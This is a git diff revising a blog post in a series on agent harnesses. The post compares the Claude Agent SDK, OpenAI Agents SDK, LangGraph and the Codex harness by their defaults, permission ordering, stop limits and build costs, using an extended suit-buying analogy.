@@ -1,9 +1,33 @@
 # 20 - The SDK and framework landscape: Agent SDK, LangGraph, and peers
 
-> **TL;DR.** An agent software development kit (SDK) is a **prebuilt harness**: it ships the loop, tools, context management, hooks and permissions that Parts I to III built by hand, and the team still supplies the custom layer. Four shapes cover the field, a batteries-included SDK, a code-first framework, a graph framework and an open harness engine, sorted by two axes: how much of the loop the product owns, and whether it is tied to one provider's models. What each shape takes away is a set of defaults, from its stop conditions to its permission resolution order, worth reading before adoption. The choice between two harnesses is settled by a paired A/B on the team's own tasks, and twenty tasks rarely settle it.
+> **TL;DR.** You don't have to build a harness from nothing: several companies hand you one, or most of one. In this post we sort these kits into four shapes, and we look for the decisions that a kit has already made for you, because that is where the surprises are. Then we try to settle "which one is better?" with an experiment. The experiment is easy to run, and it is much easier to misread.
+
+![A matrix of six components, loop, state, context management, hooks, permissions and orchestration, against the Claude Agent SDK, the OpenAI Agents SDK, LangGraph and the Codex harness. Each cell is marked built in, partial or left to you, as documented in December 2026.](diagrams/01-sdk-feature-matrix.svg)
+
+*What four kits brought along on 24 December 2026, according to their own documentation. A sketch of the field, and one that ages quickly.*
+
+<details>
+<summary>In a hurry? The whole post in one minute</summary>
+
+Reading the full post? Leave this closed, because it gives away the answers.
+
+- **A kit takes over the plumbing.** Your tools, rules, checks and tests stay your job.
+- **Two questions sort any kit:** who owns the loop, and whose models does it run?
+- **Defaults differ more than features.** Without a limit from you, one kit stops after 10 turns, one after 10,007 steps, and one not at all.
+- **Look for the order in which permissions are checked.** What an early step approves, your careful check at the end never sees.
+- **Start with a kit.** Build your own when you can name, in one sentence, what no kit can do.
+- **Twenty tasks rarely settle it.** In our simulation, a harness that was truly 6.2 points better was recognised in about one experiment out of five.
+- **The length of the adapter is the price of leaving.** Keep your tools free of the kit's own types.
+
+**Have ten minutes?** Read [Section 5](#5-what-an-sdk-takes-away) for the defaults, [Section 7](#7-settle-it-by-measuring-not-by-arguing) for the experiment, and [Section 8](#8-portability-and-lock-in) for the way out.
+
+</details>
+
+> **Before you start.**
 >
 > **Prerequisites:** [Post 02 - The anatomy of a harness](hrn-002), the eleven components and the seam between a prebuilt harness and the custom layer.
-> **Safe to skip?** Skip it if the reader can already say what each shape of agent SDK ships and takes away, find an SDK's documented permission resolution order, and size a harness A/B before trusting its verdict.
+>
+> **Safe to skip?** You can skip this post if you can already say what each shape of agent SDK ships and takes away, find an SDK's documented permission order, and size a harness A/B before trusting its verdict.
 >
 > **After reading, you will be able to:**
 >
@@ -13,77 +37,85 @@
 > - Pick the shape for a situation from an observable signal, price the build, and settle the choice with a paired A/B rather than an argument.
 > - Keep the portable half of a harness portable, and place Harness-as-a-Service and agent-to-agent protocols beside the Model Context Protocol.
 
-![A matrix of six components, loop, state, context management, hooks, permissions and orchestration, against the Claude Agent SDK, the OpenAI Agents SDK, LangGraph and the Codex harness, each cell built in, partial or the team's to build, as documented in October 2026.](diagrams/01-sdk-feature-matrix.svg)
-
-*What each shape ships, as its documentation stated it on one date: a sketch of the field, not a spec sheet.*
-
 ---
 
 ## 1. What an agent SDK provides
 
-What does an agent SDK give a team, what does it take away, and how is build-versus-buy settled by measurement rather than by argument? An agent SDK is the **prebuilt harness** of [post 02](hrn-002). It ships the components Parts I to III built: the agent loop, tool dispatch, context management, hooks and a permission model, and most also ship orchestration as sub-agents ([post 16](hrn-016)) and some of the observability of [post 21](hrn-021). A team that adopts one inherits them.
+You are giving a speech at a wedding on Saturday, and you need a suit. The shop has one on the rail that fits rather well. A tailor would make one to your measurements, from a pattern of their own. Or you could buy four metres of cloth, and decide everything yourself.
 
-What the team still supplies is the **custom layer**: its tools, its rules in a memory file, its enforcement hooks, its evaluations, and the task. One vendor draws the split on its own architecture diagram: "Your application owns product context, business rules, and tools; Codex app-server provides the agent loop and sandboxed execution" (OpenAI, ["Codex as a platform: build on the open agent harness"](https://developers.openai.com/blog/codex-as-a-platform), 19 August 2026). That is post 02's seam, drawn by a provider. An SDK removes the *plumbing* of harness engineering and leaves the part specific to the problem: "just use an SDK" and "harness engineering is dead" are different claims, and only the first can be true.
+You take the one from the rail. On Saturday you stand up, reach into the pocket for your speech, and find that the pocket is sewn shut. They often are, in new jackets. Nobody hid it from you, and nobody mentioned it either.
 
-### The case that makes the point
+An agent **software development kit (SDK)** is a suit off the rail. It is the **prebuilt harness** of [post 02](hrn-002): the agent loop, tool dispatch, context management, hooks and a permission model. Most also bring sub-agents ([post 16](hrn-016)) and some kind of trace ([post 21](hrn-021)). This post is about choosing one, and about finding the pockets.
 
-OpenAI's account of its own agent-first project is the clearest published example (Ryan Lopopolo, ["Harness engineering: leveraging Codex in an agent-first world"](https://openai.com/index/harness-engineering/), OpenAI, 11 February 2026). The first commit landed in late August 2025; five months later the repository held "on the order of a million lines of code" for an internal beta, with "roughly 1,500 pull requests" merged by three engineers, later seven, at "an average throughput of 3.5 PRs per engineer per day", and every line written by Codex. These are the vendor's figures for its own project with nothing held fixed: they show what a team can do inside a prebuilt harness, not that one harness beats another ([post 01](hrn-001)).
+What the kit cannot bring is the **custom layer**: your tools, the rules in your memory file, your hooks, your evaluations, and the task. OpenAI draws the same seam for its own product: "Your application owns product context, business rules, and tools; Codex app-server provides the agent loop and sandboxed execution" (["Codex as a platform"](https://developers.openai.com/blog/codex-as-a-platform), 19 August 2026). So "just use an SDK" can be good advice. "Harness engineering is dead" does not follow from it.
 
-The team did not write a harness; it drove Codex, and what it engineered was the custom layer. The instructive detail is a failure: "one big `AGENTS.md`" did not work, because "a giant instruction file crowds out the task, the code, and the relevant docs". What replaced it was "a short `AGENTS.md` (roughly 100 lines)" serving as a map into a structured `docs/` directory, checked by the team's own linters and continuous integration (CI) jobs. That is progressive disclosure applied to the memory file ([post 10](hrn-010)), and no SDK shipped it.
+### A team that did not write a loop
+
+The best-known example comes from OpenAI itself (Ryan Lopopolo, ["Harness engineering: leveraging Codex in an agent-first world"](https://openai.com/index/harness-engineering/), 11 February 2026). A team started with an empty repository in late August 2025. Five months later it held "on the order of a million lines of code", all written by Codex, in "roughly 1,500 pull requests". Three engineers drove it at first and seven at the end, with "an average throughput of 3.5 PRs per engineer per day".
+
+They used a ready-made harness, and most of what the article describes is custom layer. Its most useful story is a failure. "One big `AGENTS.md`" did not work, because "a giant instruction file crowds out the task, the code, and the relevant docs". A file of about 100 lines replaced it, a map that points into a `docs/` folder, and the team's own linters check that folder. No SDK brought that along ([post 10](hrn-010) explains why it works).
+
+> **Watch out.** This is one team's report about its employer's product. Nothing was held fixed, so it earns none of the grades of [post 04](hrn-004) for a claim like "Codex is better". Lines and pull requests count output and not quality, and the article says that people "may review pull requests, but aren't required to". It also warns that its result "should not be assumed to generalize without similar investment".
 
 ---
 
 ## 2. Four shapes, and the two axes that sort the rest
 
-Four shapes cover most of the field:
+Four shapes cover most of the field. (We checked all product details in this post on 24 December 2026.)
 
-- **A batteries-included agent SDK.** The Claude Agent SDK "gives you the same tools, agent loop, and context management that power Claude Code", and its capabilities table lists built-in tools, hooks, subagents, the Model Context Protocol (MCP), permissions and sessions (Anthropic, ["Agent SDK overview"](https://code.claude.com/docs/en/agent-sdk/overview), consulted October 2026). The team supplies tools, options and a goal; the loop is inside.
-- **A provider's code-first framework.** The OpenAI Agents SDK is "a very small set of primitives" composed in ordinary Python: agents, handoffs and agents as tools, and guardrails, plus sessions and built-in tracing (OpenAI, [Agents SDK documentation](https://openai.github.io/openai-agents-python/), consulted October 2026). It runs its own loop but is nearer to a library than to an application.
-- **A graph framework.** LangGraph is "a low-level orchestration framework and runtime" that "does not abstract prompts or architecture" (LangChain, [LangGraph documentation](https://docs.langchain.com/oss/python/langgraph/overview), consulted October 2026): the agent is an explicit graph of nodes and edges over a persistence layer, and the team draws the loop. LangChain's own documentation puts planning, sub-agents and context management in a separate product on top, which it calls an agent harness.
-- **An open harness engine to embed.** The Codex harness behind OpenAI's Codex app, command-line interface (CLI) and editor extension is the `openai/codex` repository, Apache-2.0 and public since April 2025. "Codex as a platform" offers it as `codex exec` for bounded jobs, the Codex SDK for programmatic control, and app-server for persistent threads, streamed events and approval requests, and says "The open-source layer is the harness and integration surface; model access and managed services remain separate."
+- **A batteries-included SDK: the suit off the rail.** The [Claude Agent SDK](https://code.claude.com/docs/en/agent-sdk/overview) gives you "the same tools, agent loop, and context management that power Claude Code". You supply tools, options and a goal, and the loop is inside.
+- **A code-first framework: made to measure.** The [OpenAI Agents SDK](https://openai.github.io/openai-agents-python/) offers "a very small set of primitives" that you combine in ordinary Python: agents, handoffs from one agent to another, and guardrails. It runs the loop, and you write the program around it.
+- **A graph framework: the tailor's workshop.** [LangGraph](https://docs.langchain.com/oss/python/langgraph/overview) is "a low-level orchestration framework and runtime" that "does not prescribe prompts or agent architecture". You draw the loop yourself, as a graph of nodes and edges, on top of a layer that saves its state.
+- **An open harness engine: a suit with its pattern published.** The Codex harness is [open source](https://learn.chatgpt.com/docs/open-source) under the Apache-2.0 licence. You can embed it through `codex exec` for single jobs, the Codex SDK for programs, or app-server for conversations that stay open. The models are not included: "model access and managed services remain separate" (["Codex as a platform"](https://developers.openai.com/blog/codex-as-a-platform)).
 
-A harness of one's own is the fifth option, priced in the section on choosing a shape, because it is a decision about cost rather than a product on a shelf.
+The roll of cloth is the fifth option, a harness of your own. We price it in Section 6.
 
-The field is wider: Google's Agent Development Kit, Microsoft's [Agent Framework](https://devblogs.microsoft.com/semantic-kernel/migrate-your-semantic-kernel-and-autogen-projects-to-microsoft-agent-framework-release-candidate/), "the successor to Semantic Kernel and AutoGen" (Dmytro Struk and Shawn Henry, Microsoft, 19 February 2026), Pydantic AI, smolagents, CrewAI. A review would date within a quarter, so two axes are more useful than a list: **how much of the loop the product owns**, and **whether it is tied to one provider's models**. The figure below places the options on both; the Reference Implementations section of [awesome-harness-engineering](https://github.com/ai-boost/awesome-harness-engineering) (ai-boost, GitHub, consulted October 2026) is the living list this paragraph is not.
+There are many more: Google's Agent Development Kit, Pydantic AI, smolagents, CrewAI. A list is out of date within months. When Microsoft's [Agent Framework](https://devblogs.microsoft.com/agent-framework/microsoft-agent-framework-version-1-0/) reached version 1.0 in April 2026, it united two older kits, Semantic Kernel and AutoGen. Today [AutoGen](https://github.com/microsoft/autogen) is archived and gets no more security fixes.
 
-![Four cells on two axes. Columns: the team draws the loop, or the product ships it. Rows: one provider's models by default, above, and any provider's models, below. Product's loop, one provider: the Claude Agent SDK and the Codex harness. Product's loop, any provider: the OpenAI Agents SDK. Team's loop, any provider: LangGraph and a harness of one's own. Team's loop, one provider: a loop over one client SDK, as this series' builds are.](diagrams/02-build-vs-buy.svg)
+Two questions last longer than any list: **how much of the loop the product owns**, and **whether it is tied to one provider's models**.
 
-*Two questions place any product before its documentation is read: who owns the loop, and whose models it runs.*
+![Four cells on two axes. Columns: you draw the loop, or the product ships it. Rows: built for one provider's models, above, and built for any provider's models, below. Product's loop, one provider: the Claude Agent SDK and the Codex harness. Product's loop, any provider: the OpenAI Agents SDK and Deep Agents. Your loop, any provider: LangGraph and a harness of your own. Your loop, one provider: a loop over one client SDK, as in this series' projects.](diagrams/02-build-vs-buy.svg)
 
-The sibling series read several of these hosts from the token side, pricing a memory file, a skill and a tool schema inside the window ([the modern agentic workflow](ctx-026) in *Context Engineering*); this post asks what they ship as runtime machinery.
+*Who owns the loop, and whose models does it run? With these two answers you can place a kit that did not exist when we drew this.*
+
+Both kits in the top right corner can be pointed elsewhere. Claude models also come through several clouds, and Codex accepts other providers in its configuration. The OpenAI Agents SDK also starts with an OpenAI model, but it documents other providers as a normal choice. So the row is a judgement.
+
+> **Good to know.** One company can sell several shapes. LangChain also makes [Deep Agents](https://docs.langchain.com/oss/python/deepagents/overview), which adds planning, sub-agents, file tools and context management on top of LangGraph. [Its documentation](https://docs.langchain.com/oss/python/concepts/products) calls Deep Agents and the Claude Agent SDK "harnesses", the OpenAI Agents SDK a "framework" and LangGraph a "runtime".
 
 ---
 
 ## 3. What each one actually ships
 
-Naming products teaches nothing; naming their primitives and the box on the map each fills teaches the map. The table is a translation dictionary, not a scorecard, from the documentation named above, consulted October 2026.
+Each kit has its own words for things that you already know. This table is a dictionary and not a scorecard:
 
-| Shape (example) | Its own vocabulary | Where it lands on the map |
+| Kit | Its own words | On our map |
 |---|---|---|
-| **Batteries-included SDK** (Claude Agent SDK) | hooks on lifecycle events (`PreToolUse`, `PostToolUse`, `PreCompact` and more); permission modes (`default`, `acceptEdits`, `plan`, `dontAsk`, `auto`, `bypassPermissions`); MCP servers; subagents; sessions to resume or fork; automatic compaction | hooks ([post 13](hrn-013)); permissions ([post 14](hrn-014)); tools and MCP ([post 07](hrn-007)); orchestration; context management ([post 09](hrn-009)) |
-| **Code-first framework** (OpenAI Agents SDK) | agents; handoffs; guardrails, input guardrails by default in parallel with the agent and tool guardrails around each function-tool call; `needs_approval` per tool; sessions; built-in tracing | orchestration; hooks; permissions ([post 15](hrn-015)); state ([post 08](hrn-008)); observability ([post 21](hrn-021)) |
-| **Graph framework** (LangGraph) | a typed state graph of nodes and edges; checkpointers that save a snapshot "at each super-step"; `interrupt()` and resume; time travel across checkpoints | the loop, drawn by the team ([post 03](hrn-003)); durable state; permissions, as approval gates; replay |
-| **Open harness engine** (Codex) | `codex exec`; app-server threads that start, resume and fork, with compaction and approval requests; the Codex SDK; hooks; sandbox and approval policy | the loop; context management; permissions: sandboxes ([post 14](hrn-014)) and approvals |
+| **Claude Agent SDK** | hooks such as `PreToolUse`; permission modes from `plan` to `bypassPermissions`; subagents; sessions that you can resume or fork; automatic compaction | hooks ([post 13](hrn-013)), permissions ([post 14](hrn-014)), orchestration, state, context management ([post 09](hrn-009)) |
+| **OpenAI Agents SDK** | handoffs; guardrails, by default *in parallel* with the agent for its input, and around each call for tools; `needs_approval`; sessions; tracing; sandbox agents | orchestration, hooks, permissions ([post 15](hrn-015)), state ([post 08](hrn-008)), observability |
+| **LangGraph** | nodes and edges; checkpointers, which save a snapshot "at each super-step", one tick of the graph; `interrupt()`; time travel | the loop, drawn by you ([post 03](hrn-003)); state; approval, as a pause |
+| **Codex harness** | threads that you can start, resume and fork; compaction; hooks; sandbox and approval policy; subagents | loop, state, context management, hooks, permissions, orchestration |
 
-The instructive column is the one the table cannot show: what each shape does *not* give.
+The more useful column is the one that no vendor prints: what you do *not* get.
 
-- A batteries-included SDK does not give explicit control flow. A branch its loop does not make has to go through its hooks and options, or nowhere; that is the price of a free loop.
-- A code-first framework gives places to put checks but no verifier ([post 11](hrn-011)), and its stop condition is a turn cap that raises `MaxTurnsExceeded` unless an error handler is passed (OpenAI, ["Running agents"](https://openai.github.io/openai-agents-python/running_agents/), consulted October 2026).
-- A graph framework gives no compaction policy, no permission model and no sandbox: it gives the machinery to express a loop, and `interrupt()` as an approval primitive.
-- An open engine does not include model access or the vendor's hosted services. The engine can be forked; the tokens cannot.
+- **Batteries-included:** control over the path. If you need a branch that its loop does not have, it must fit into a hook or an option.
+- **Code-first:** a check of the result. There are places for one, and you write it ([post 11](hrn-011)). An ordinary agent compacts long histories only if you ask for it; a sandbox agent does so by default.
+- **Graph:** compaction, permission rules and a sandbox. It gives you a pause for a person, and nothing that says when to pause.
+- **Open engine:** the models, and the vendor's hosted services. You can copy the engine. You cannot copy the tokens.
 
-The hero matrix is illustrative and dated: a mark records what the named page documented in October 2026, and "partial" means this section qualifies it. The OpenAI Agents SDK's context management is partial because compaction is an opt-in session wrapper, `OpenAIResponsesCompactionSession`, and its permissions because approval is set per tool, by a flag or a per-call callable, with no rule language or modes (OpenAI, "Sessions" and ["Human-in-the-loop"](https://openai.github.io/openai-agents-python/human_in_the_loop/), consulted October 2026). LangGraph's orchestration is partial because the team draws any multi-agent topology itself, and its permissions because `interrupt()` pauses the graph for a human, the mechanism of [post 15](hrn-015), with no rules around it. Its state cell is where a graph framework is strongest: a run interrupted at any node resumes there, but only on a durable checkpointer, because with `InMemorySaver` "When the process restarts, all checkpoints are lost" (LangChain, ["Persistence"](https://docs.langchain.com/oss/python/langgraph/persistence), consulted October 2026).
+That explains the cells marked "partial" in the first figure. In the OpenAI Agents SDK, compaction for an ordinary agent is a [session wrapper](https://openai.github.io/openai-agents-python/sessions/) that you add, and approval is set [tool by tool](https://openai.github.io/openai-agents-python/human_in_the_loop/). In LangGraph, `interrupt()` holds a call for a person, without rules around it, and you draw a team of agents yourself.
+
+> **Watch out.** "It can resume" depends on where the state is kept. LangGraph's `InMemorySaver` works beautifully in a test. But "When the process restarts, all checkpoints are lost" ([documentation](https://docs.langchain.com/oss/python/langgraph/persistence)). In production, use a checkpointer that writes to a database, and restart the process once to see.
 
 ---
 
 ## 4. The shape of the code
 
-The difference between shapes shows in about a dozen lines. The block below is not run: it is the two vendors' documented shapes, the Claude Agent SDK's `query` with `ClaudeAgentOptions` (Anthropic, ["How the agent loop works"](https://code.claude.com/docs/en/agent-sdk/agent-loop)) and LangGraph's `StateGraph` with a checkpointer (LangChain, "Graph API" and "Persistence"), consulted October 2026, with the team's own functions left as names:
+Here are two shapes side by side, as the vendors document them ([agent loop](https://code.claude.com/docs/en/agent-sdk/agent-loop), [graph API](https://docs.langchain.com/oss/python/langgraph/graph-api)). The names of your own functions are left open, so this is for reading and not for running:
 
 ```python
 # A: a batteries-included SDK owns the loop; the team supplies tools, options and a goal.
 options = ClaudeAgentOptions(allowed_tools=["Read", "Edit", "Bash"], max_turns=30,
-                             hooks={"PreToolUse": [HookMatcher(matcher="Bash", hooks=[deny_list])]})
+                             hooks={"PreToolUse": [HookMatcher(matcher="Bash", hooks=[deny_list], on_failure="block")]})
 async for message in query(prompt="add a test for the parser and make it pass", options=options):
     ...
 
@@ -99,9 +131,27 @@ result = app.invoke({"task": "add a test for the parser and make it pass"},
                     config={"configurable": {"thread_id": "run-1"}})
 ```
 
-The SDK hides the loop and streams back messages; the graph framework hands over the loop to wire, in eight statements that block A never writes. The two that carry the argument are the last two of block B: the checkpointer passed at compile time and the thread identifier passed at invoke time make the run resumable, inspectable and forkable. That is what the extra lines buy, and a team that does not need it pays for nothing.
+A hides the loop. B makes you draw it, in eight statements. The last two are what you are paying for: `checkpointer` says where the state is saved, and `thread_id` says which run it belongs to. With them, the run can stop, be inspected, and go on later.
 
-[`two_shapes.py`](codebox) runs the comparison without either vendor's package. Shape A is the loop of [post 24](hrn-024)'s companion, which owns the control flow; shape B is a small standard-library graph with explicit edges, a dictionary for a checkpointer and an interrupt before the node that acts. One scripted model, one shared tool function:
+> **Watch out.** `allowed_tools` in block A sounds like a list of the tools that the agent may use. It is a list of the tools that *nobody is asked about*. Other tools still exist, and calls to them go on to the permission mode. With a bare `"Bash"` in the list, almost every shell command runs, and the deny-list hook is the main thing in its way ([post 13](hrn-013) shows how much such a hook misses).
+
+[`two_shapes.py`](codebox) builds both shapes without a vendor's package. Shape A is the loop of the project from [post 24](hrn-024), and shape B is a small graph with a dictionary as its checkpointer. Both get the same scripted model, the same tool and the same task: which version does `config.txt` pin?
+
+> **Predict first.** Shape B is also stopped before its tool call, and a second graph finishes the run from the saved state. How do the token counts of the two shapes compare?
+>
+> - **A.** They are the same.
+> - **B.** The graph uses more, because it stopped and had to start again.
+> - **C.** The loop uses more, because it keeps the whole history.
+
+<details>
+<summary>Check your prediction</summary>
+
+**A.** Both make 2 model calls, with 296 input and 52 output tokens (counted with OpenAI's o200k_base). The model sees only the messages, and those are identical. It cannot tell whether a `while` loop or a graph has sent them. The second graph repeated nothing, because the first model call was already in the checkpoint.
+
+</details>
+
+<details>
+<summary>Show the script's output</summary>
 
 ```text
 task: Which version does config.txt pin? Answer with the version only.
@@ -112,51 +162,93 @@ transcript of both: tool_use read_file {"path": "config.txt"} -> tool_result "na
 same transcript, same tokens: True
 ```
 
-Same requests, same tokens (counted with tiktoken, so illustrative). What differs is who wrote the loop and what survives a stop: shape B was halted before its tool call, and a second graph that shared only the checkpointer finished the run. Neither shape is better in the abstract. A plain reason-act-observe loop drawn as a graph is a state machine with two states, a diagram of a `while` loop rather than an improvement on one, until the run needs to stop and come back.
+</details>
+
+So a plain loop, drawn as a graph, is still a plain loop, now with a diagram. The extra lines earn their place when the path itself is special, or when a run has to stop at any step and come back.
 
 ---
 
 ## 5. What an SDK takes away
 
-"Know what it takes away" is useless advice without a list. Seven things are worth checking before adopting an SDK, because each is a decision this series made deliberately and the SDK has already made:
+Now for the pockets. This series has made seven decisions with some care. A kit has already made them for you, so look each one up before you sign:
 
-- **The stop conditions.** [Post 19](hrn-019) reserves the budget *before* the call that would breach it. Which exits does the SDK implement, is the ceiling enforced or advisory, and does a guard exit leave a resumable position? The Claude Agent SDK is a worked answer: `max_turns` counts tool-use turns only, it and `max_budget_usd` default to no limit, and spend is compared with the cap after each response arrives, so "Spend can therefore pass the cap by up to the cost of that one response" (Anthropic, "How the agent loop works", consulted October 2026). A guard exit returns `error_max_turns` or `error_max_budget_usd` with a session identifier to resume from.
-- **The context-management policy.** When does it compact, what does it drop, and can anyone see what was dropped? An SDK that summarises the middle of a run has made a [post 09](hrn-009) decision, and a summary that discarded the wrong thing looks exactly like a model that forgot.
-- **Error and retry semantics.** Does a failing tool return an observation, as [post 06](hrn-006) requires, or raise into the process? Do the SDK's own retries count against the budget?
-- **The permission granularity.** Per tool, or per call with arguments? [Post 15](hrn-015) starts at tool granularity and narrows to arguments where the coarse version fires on things nobody needs to see; in its illustrative session, narrowing one policy took a gate from 34 requests per run to 3.
-- **The hook lifecycle.** Which events can a hook observe, and which can *stop* a call? By [post 13](hrn-013)'s test, a hook that can only comment after the fact is a report, not a gate; only the points in front of an action can block it.
-- **The trace format.** Is a gate's refusal distinguishable from a success ([post 14](hrn-014))? [Post 21](hrn-021) lists what a usable span carries: the stop reason, tokens per model call, and sub-agent work nested.
-- **The upgrade cadence.** A fast-moving SDK changes underneath its users, a maintenance cost that belongs inside the build-versus-buy sum.
+- **Stopping.** Which of the four exits does it have, and are its limits on?
+- **Context.** When does it compact, and can you see what was dropped? If a summary loses the wrong thing, it looks like a model that forgot ([post 09](hrn-009)). Anthropic's page says that instructions from early in the conversation may be lost, and sends standing rules to `CLAUDE.md`.
+- **Errors.** Does a failing tool come back as an observation ([post 06](hrn-006)), or does it end your program? Do retries count against the budget? In the Claude Agent SDK, a run that ends on a failed API request still carries the label `success`, next to a second field, `is_error`, that says true.
+- **Permissions.** Can a rule look at the arguments, or only at the tool? In [post 15](hrn-015)'s example, looking at the arguments cut 34 requests per run to 3.
+- **Hooks.** Which ones can *stop* a call? One that runs afterwards writes a report ([post 13](hrn-013)).
+- **The trace.** Can you tell a refusal from a success ([post 14](hrn-014))? And where is the trace sent?
+- **The pace.** How often does it break your code? The OpenAI Agents SDK went from 0.20 to 0.29 between August and December 2026, and [its changelog](https://openai.github.io/openai-agents-python/release/) lists changes to check for four of those versions.
 
-### One question, worked
+### Stopping
 
-Take the permission question against a real SDK. The Claude Agent SDK evaluates a tool call in six steps: hooks, deny rules, ask rules, the permission mode, allow rules, and only then the `canUseTool` callback (Anthropic, ["Configure permissions"](https://code.claude.com/docs/en/agent-sdk/permissions), Claude Agent SDK documentation, consulted October 2026). The answer to "per tool, or per call with arguments?" is therefore *both*, and the part worth learning is the precedence.
+> **Predict first.** Your agent runs on the Claude Agent SDK and finishes a job in about 25 turns. You move it to the OpenAI Agents SDK. You never set a limit on turns, and you don't set one now. What happens?
+>
+> - **A.** It works as before, because no limit was set.
+> - **B.** It breaks off with an error after 10 turns.
+> - **C.** It runs on after the job is done, because nothing tells it to stop.
 
-Two consequences fall out of the order. A deny rule sitting *ahead* of the mode is what makes an aggressive mode survivable: "If a deny rule matches, the tool is blocked, even in `bypassPermissions` mode." And the callback sitting *last* is the argument-level granularity of [post 15](hrn-015), which anything approved by an earlier step never reaches. The page states it as a warning, "Auto-approved tools never reach `canUseTool`", so checks placed only in the callback are "silently bypassed for that tool", a defect that produces no error message.
+<details>
+<summary>Check your prediction</summary>
 
-The transferable lesson is the artefact to look for: for every SDK under evaluation, find the documented **resolution order**. An SDK that publishes none has still made the decision, somewhere nobody outside can read.
+**B.** The new kit has a limit that you did not set. In answer C, the final answer still ends the run: that is exit (1), and both kits have it. The opposite move is the more expensive surprise. There, a run that never finishes has lost the limit that used to catch it, and nobody told you that it was there.
+
+</details>
+
+| Kit | If you set no limit | At the limit |
+|---|---|---|
+| Claude Agent SDK | no limit on turns or on money | a result marked `error_max_turns` or `error_max_budget_usd`, with a session that you can resume |
+| OpenAI Agents SDK | [10 turns](https://openai.github.io/openai-agents-python/running_agents/) | raises `MaxTurnsExceeded`, unless you pass a handler |
+| LangGraph | [10,007 super-steps](https://docs.langchain.com/oss/python/langgraph/graph-api) | raises `GraphRecursionError` |
+
+For Codex, we found no limit on turns in the pages that we read.
+
+The budget needs a second look too. The Claude Agent SDK compares the money spent with your cap *after* each response, so "Spend can therefore pass the cap by up to the cost of that one response", plus whatever running sub-agents still spend ([agent loop](https://code.claude.com/docs/en/agent-sdk/agent-loop)). [Post 19](hrn-019) reserves the money before the call.
+
+### Permissions, and the order that decides
+
+The Claude Agent SDK checks a tool call in [six steps](https://code.claude.com/docs/en/agent-sdk/permissions): hooks, deny rules, ask rules, the permission mode, allow rules, and last your own function, the `canUseTool` callback. The order matters more than the list. Deny rules come before the mode, so they hold even in `bypassPermissions`. The callback comes at the end, and "Auto-approved tools never reach `canUseTool`". Checks that you put only there are "silently bypassed".
+
+You already met the consequence in block A. Suppose that you add a careful callback to it, one that reads each shell command. The bare `"Bash"` in `allowed_tools` approves the command one step earlier, and your function is hardly ever called. A check for *every* call belongs in a hook, and the hook needs `on_failure="block"`. Without it, a check that crashes [lets the call go on](https://code.claude.com/docs/en/agent-sdk/hooks) to the next steps, and here `"Bash"` approves it ([post 13](hrn-013)).
+
+The mode has a default as well. Claude Code in the terminal now starts in `auto` mode, where a classifier model judges risky calls ([post 15](hrn-015)). The SDK runs the same engine and starts in `default` mode. There, a call that needs approval is refused if neither a rule, a hook nor a callback approves it.
+
+So look for the documented **order** in any kit. If there is none, the order still exists, and you will find it out in production.
+
+> **Find the mistake.** A team uses the OpenAI Agents SDK, with an input guardrail that recognises harmful requests. "If somebody asks for something harmful, the guardrail stops the run," they write, "so no tool ever runs for such a request." They changed no settings. Look at the table in Section 3. What is wrong?
+
+<details>
+<summary>Show the mistake</summary>
+
+**The guard and the agent start at the same time.** By default an input guardrail runs in parallel, to save time. When it raises the alarm, "the agent may have already consumed tokens and executed tools before being cancelled" ([guardrails](https://openai.github.io/openai-agents-python/guardrails/)). With `run_in_parallel=False` the agent waits for the verdict. The verdict can still be wrong, so a dangerous tool needs a check of its own.
+
+</details>
+
+### Where the trace goes
+
+The OpenAI Agents SDK records a trace of each run from the start, which is good practice. By default it also [sends that trace to OpenAI](https://openai.github.io/openai-agents-python/tracing/), with the inputs and outputs of model and tool calls in it. If your tools read customer data, this pocket matters: a setting leaves the contents out, another switches tracing off, and you can send traces elsewhere.
+
+> **Tip.** Write the seven answers on one page, with the version of the kit and the date. At the next upgrade, check that page first. Then you compare defaults with defaults, and not with your memory.
 
 ---
 
 ## 6. Which shape a team is in
 
-The default is an SDK, and a harness of one's own is a choice to be earned.
+Start with a kit. Your own harness has to earn its place. "Do we need unusual control flow?" invites an opinion, so look for something that you can observe:
 
-Questions such as "is unusual control flow needed?" are answered by preference, so the table replaces each with a signal that can be observed:
-
-| The signal observable today | The shape it points at | What it costs |
+| What you observe | Shape | What it costs |
 |---|---|---|
-| One model in production, no concrete plan to switch | that model's own SDK, as the reference fit to measure against | portability, and a rewrite if the plan changes |
-| Branch logic the SDK's loop keeps fighting, or runs that must survive a process restart | a graph framework | the batteries: compaction, permissions and sandboxing become the team's |
-| The vendor's loop and sandbox wanted inside the team's own product surface | an open harness engine, embedded | the integration work; model access is still rented |
-| Nobody can name the SDK feature that would be given up | a batteries-included SDK, not a build | nothing; this is the cheap answer |
-| A requirement no shipped harness expresses, stated in one sentence | a harness of one's own | everything in the sum below, plus its maintenance |
+| One model in production, and no concrete plan to change it | that provider's SDK, as the first thing to measure | portability |
+| You keep fighting the kit's loop, or need a path that it does not have | a graph framework | compaction, permissions and the sandbox become your job |
+| You want an agent, with its sandbox, inside your own product | an open engine | integration work, and you still rent the model |
+| Nobody can name a feature that you would miss | a batteries-included SDK | the decisions of Section 5 |
+| No kit can do what you need, and you can say what in one sentence | your own | the sum below, and the upkeep |
 
-The last two rows are the useful ones: "nobody can name what would be given up" is a testable statement about the team rather than a claim about the tools, and it is often the true one. The first row carries a caveat. A model's own SDK carries the conventions the model was trained against, which makes it the natural first harness to try, but [post 04](hrn-004) found the best harness for a task is not necessarily the one the model was post-trained with: the vendor's SDK is a baseline to measure against, not a guaranteed best. Fit the harness to the model, then measure.
+The first row says "measure". A provider's kit carries the habits that its models were trained with. That makes it a good first candidate and not a sure winner ([post 04](hrn-004)).
 
-### Price the build before choosing it
+### What a roll of cloth costs
 
-This series builds two harnesses from scratch, so the last row's cost can be counted rather than estimated. [`build_cost.py`](codebox) reads the two companions:
+This series builds two harnesses from scratch, so we can count. [`build_cost.py`](codebox) reads their files:
 
 ```text
 Build #1: 520 implementation lines, 138 test lines, 10 tests
@@ -164,23 +256,35 @@ Build #2: 728 implementation lines, 233 test lines, 13 tests
 union: Build #2's 728 implementation lines plus Build #1's 75-line verifier = 803
 ```
 
